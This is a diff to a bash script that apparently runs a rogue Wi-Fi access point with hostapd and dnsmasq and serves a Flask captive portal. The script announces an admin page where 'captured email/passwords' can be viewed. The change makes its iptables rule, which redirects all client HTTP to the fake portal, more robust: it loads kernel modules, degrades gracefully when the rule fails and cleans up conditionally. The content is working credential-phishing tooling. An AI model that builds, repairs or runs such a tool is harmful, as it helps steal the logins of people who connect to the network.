@@ -66,7 +66,8 @@ cleanup(){
   [[ -n "$FLASK_PID"   ]] && kill "$FLASK_PID"   2>/dev/null || true
   [[ -n "$DNSMASQ_PID" ]] && kill "$DNSMASQ_PID" 2>/dev/null || true
   [[ -n "$HOSTAPD_PID" ]] && kill "$HOSTAPD_PID" 2>/dev/null || true
-  iptables -t nat -D PREROUTING -i "$IFACE" -p tcp --dport 80 -j REDIRECT --to-ports 80 2>/dev/null || true
+  [[ "${REDIRECT_ADDED:-0}" == "1" ]] && \
+    iptables -t nat -D PREROUTING -i "$IFACE" -p tcp --dport 80 -j REDIRECT --to-ports 80 2>/dev/null || true
   ip addr flush dev "$IFACE" 2>/dev/null || true
   rm -rf "$TMP"
   echo "[*] done. (you may need to restart your network service, e.g."
@@ -102,11 +103,22 @@ dnsmasq -C "$TMP/dnsmasq.conf" -d >"$TMP/dnsmasq.log" 2>&1 & DNSMASQ_PID=$!
 sleep 1
 kill -0 "$DNSMASQ_PID" 2>/dev/null || { echo "dnsmasq failed:"; cat "$TMP/dnsmasq.log"; exit 1; }
 
-# Force the captive-portal popup: redirect ALL outbound HTTP (port 80) from clients
-# to the local portal, so the device's connectivity probe lands on our page even if
-# its DNS is cached/encrypted. This is the rule that makes the sign-in page auto-open.
-echo "[*] redirecting client HTTP -> portal (triggers the captive popup)"
-iptables -t nat -A PREROUTING -i "$IFACE" -p tcp --dport 80 -j REDIRECT --to-ports 80
+# Best-effort: redirect client HTTP (port 80) to the local portal so the device's
+# connectivity probe lands on our page even if its DNS is cached. The portal also works
+# via the dnsmasq DNS catch-all, so if the REDIRECT target/module is unavailable we warn
+# and continue instead of aborting.
+REDIRECT_ADDED=0
+echo "[*] trying HTTP -> portal redirect (helps trigger the captive popup)"
+modprobe iptable_nat 2>/dev/null || true
+modprobe xt_REDIRECT 2>/dev/null || true
+if iptables -t nat -A PREROUTING -i "$IFACE" -p tcp --dport 80 -j REDIRECT --to-ports 80 2>/dev/null; then
+  REDIRECT_ADDED=1
+  echo "    redirect active."
+else
+  echo "    NOTE: REDIRECT unavailable on this kernel (no xt_REDIRECT/iptable_nat module)."
+  echo "    Not fatal - the portal still works via DNS. If the popup doesn't appear,"
+  echo "    browse to http://$GW/ or http://neverssl.com on the client."
+fi
 
 echo "[*] starting Flask portal on $GW:80"
 echo "    >>> view captured email/passwords at:  http://$GW/admin  <<<"
